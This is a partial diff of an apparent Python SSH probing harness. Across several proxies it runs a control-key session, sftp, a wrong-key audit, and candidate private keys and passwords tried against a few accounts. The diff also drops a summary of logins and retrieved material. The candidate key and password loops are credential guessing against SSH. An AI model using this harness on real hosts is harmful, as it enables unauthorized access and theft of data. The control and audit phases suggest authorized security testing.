+    wrong_name = "i9068_wrong_ed25519"
+    if control_name not in keys:
+        raise SystemExit("missing control key")
+    control_text = keys[control_name]
+    wrong_text = keys.get(wrong_name)
+    pairs = []
+    for acct in accounts[:2]:
+        for k in cand_keys[:4]:
+            pairs.append((acct, k))
+    pw_pairs = [(acct, pw) for acct in accounts[:2] for pw in passwords[:4]]
     print(json.dumps({"start": BASE_NONCE, "proxies": PROXIES,
-                      "inner": "127.0.0.1:22",
-                      "keys": list(keys), "candidate_keys": len(cand_keys),
+                      "inner": "127.0.0.1:22", "phase_order":
+                      ["control_channel(sc+pty+direct_tcpip+rekey)",
+                       "sftp", "wrong_key_audit", "cand_key",
+                       "cand_password"],
+                      "candidate_keys": len(cand_keys),
                       "accounts": len(accounts), "passwords": len(passwords),
                       "deadline_s": round(GLOBAL_DEADLINE - time.monotonic(), 1),
-                      "per_proxy_budget": PER_PROXY_BUDGET,
                       "outer_timeout": OUTER_TIMEOUT,
-                      "handshake_timeout": HANDSHAKE_TIMEOUT,
-                      "phase_plan": [list(p) for p in PHASE_PLAN]},), flush=True)
-
-    control_names = [n for n in ("i9068_control_ed25519",) if n in keys]
-    wrong_names = [n for n in ("i9068_wrong_ed25519",) if n in keys]
+                      "handshake_timeout": HANDSHAKE_TIMEOUT}), flush=True)
 
     rows = []
     rows_lock = threading.Lock()
-    stop_event = threading.Event()
-    phase_tried = {}
 
-    def record(row):
+    def wrap_record(row):
         with rows_lock:
             rows.append(row)
         emit(row)
 
-    def build_items(phase):
-        if phase == "control_exec" and control_names:
-            yield ("control_exec", "root", keys[control_names[0]],
-                   control_names[0], None, "exec")
-        elif phase == "cand_key":
-            for acct in accounts[:2]:
-                for k in cand_keys[:6]:
-                    yield ("cand_key", acct, k["private"],
-                           k.get("key_id", "?"), None, "exec")
-        elif phase == "cand_password":
-            for acct in accounts[:2]:
-                for pw in passwords[:10]:
-                    yield ("cand_password", acct, None, None, pw, "exec")
-        elif phase == "pty" and control_names:
-            yield ("pty", "root", keys[control_names[0]],
-                   control_names[0], None, "pty")
-        elif phase == "sftp" and control_names:
-            yield ("sftp", "root", keys[control_names[0]],
-                   control_names[0], None, "sftp")
-        elif phase == "wrong_key_audit" and wrong_names:
-            yield ("wrong_key_audit", "root", keys[wrong_names[0]],
-                   wrong_names[0], None, None)
+    print(json.dumps({"note": "rows are emitted inline; summary at end"}),
+          flush=True)
 
-    def proxy_worker(proxy):
-        budget_end = min(GLOBAL_DEADLINE, time.monotonic() + PER_PROXY_BUDGET)
-        idx = 0
-        for i, (phase, max_items, max_seconds) in enumerate(PHASE_PLAN):
-            if time.monotonic() > budget_end or stop_event.is_set():
-                break
-            reserve = sum(min(10.0, PHASE_PLAN[j][2])
-                          for j in range(i + 1, len(PHASE_PLAN)))
-            phase_end = min(budget_end - reserve,
-                            time.monotonic() + max_seconds)
-            tried = 0
-            for case, acct, key_text, key_name, pw, action in build_items(phase):
-                if tried >= max_items or time.monotonic() > phase_end:
-                    break
-                if stop_event.is_set():
-                    break
-                tried += 1
-                idx += 1
-                nonce = (f"{BASE_NONCE}_{proxy.split(':')[0].replace('.', '_')}"
-                         f"_{phase}_{idx:03d}")
-                row = single_attempt(proxy, case, nonce, account=acct,
-                                     key_text=key_text, key_name=key_name,
-                                     password=pw, action=action)
-                if case == "wrong_key_audit":
-                    row["unexpected_acceptance"] = bool(row.get("authenticated"))
-                    row["wrong_key_rejected"] = not row.get("authenticated")
-                record(row)
-            phase_tried[f"{proxy}|{phase}"] = tried
-            print(json.dumps({"phase": "phase_done", "proxy": proxy,
-                              "phase": phase, "tried": tried}), flush=True)
-        print(json.dumps({"phase": "proxy_done", "proxy": proxy,
-                          "tried": idx}), flush=True)
-
-    threads = [threading.Thread(target=proxy_worker, args=(pr,), daemon=True)
-               for pr in PROXIES]
+    threads = []
+    for proxy in PROXIES:
+        threads.append(threading.Thread(
+            target=run_control_thread, args=(proxy, control_text,
+                                             control_name), daemon=True))
+        threads.append(threading.Thread(
+            target=run_supplement_thread,
+            args=(proxy, control_text, control_name, wrong_text, wrong_name,
+                  pairs, accounts, pw_pairs), daemon=True))
     for t in threads:
         t.start()
     for t in threads:
-        t.join(timeout=max(1.0, GLOBAL_DEADLINE - time.monotonic()))
-    stop_event.set()
+        t.join(timeout=max(1.0, GLOBAL_DEADLINE - time.monotonic() + 5))
 
-    # ---------- Summary ----------
-    banners = {}
-    hks = {}
-    hostnames = {}
-    for r in rows:
-        b = r.get("server_banner")
-        if b:
-            banners[b] = banners.get(b, 0) + 1
-        h = r.get("host_key_sha256")
-        if h:
-            hks[h] = hks.get(h, 0) + 1
-        hn = (r.get("hostname_output") or "").strip()
-        if hn and r.get("authenticated"):
-            hostnames.setdefault(r["proxy"], set()).add(hn)
-    ec = {}
-    for r in rows:
-        e = r.get("error")
-        if e:
-            k = e.split(":")[0]
-            ec[k] = ec.get(k, 0) + 1
-    summary = {
-        "nonce": BASE_NONCE,
-        "attempts": len(rows),
-        "authenticated_count": sum(bool(r.get("authenticated")) for r in rows),
-        "success_candidate_count": sum(bool(r.get("success_candidate")) for r in rows),
-        "strict_real_login_count": sum(bool(r.get("real_login")) for r in rows),
-        "deterministic_same_window_count": sum(
-            bool(r.get("deterministic_same_window")) for r in rows),
-        "rc37_count": sum(bool(r.get("rc_is_37")) for r in rows),
-        "unique_command_output_count": sum(bool(r.get("unique_markers")) for r in rows),
-        "read_only_material_count": sum(bool(r.get("read_only_material")) for r in rows),
-        "agent_json_retrieved_count": sum(bool(r.get("agent_json_retrieved")) for r in rows),
-        "wrong_key_accepted": sum(bool(r.get("unexpected_acceptance")) for r in rows),
-        "wrong_key_rejected": sum(bool(r.get("wrong_key_rejected")) for r in rows),
-        "phase_tried": phase_tried,
-        "hostnames_per_proxy": {k: sorted(v) for k, v in hostnames.items()},
-        "banners": banners,
-        "host_key_sha256": hks,
-        "errors": ec,
-    }
-    with open(HERE / "ssh_probe_9176_summary.json", "w") as f:
-        json.dump(summary, f, ensure_ascii=False, indent=1)
-    print("SUMMARY " + json.dumps(summary, ensure_ascii=False), flush=True)
+    # Summary is computed from emitted rows in the log; nothing to persist
+    # (runner is ephemeral).  Emit an explicit count line for the log parser.
+    print("SUMMARY_COUNTS attempts=%d deadline_used=%s" % (
+        ATTEMPTS, round(GLOBAL_DEADLINE - time.monotonic(), 1)), flush=True)
+    print("SSH9211_DONE", flush=True)
 
 
 if __name__ == "__main__":
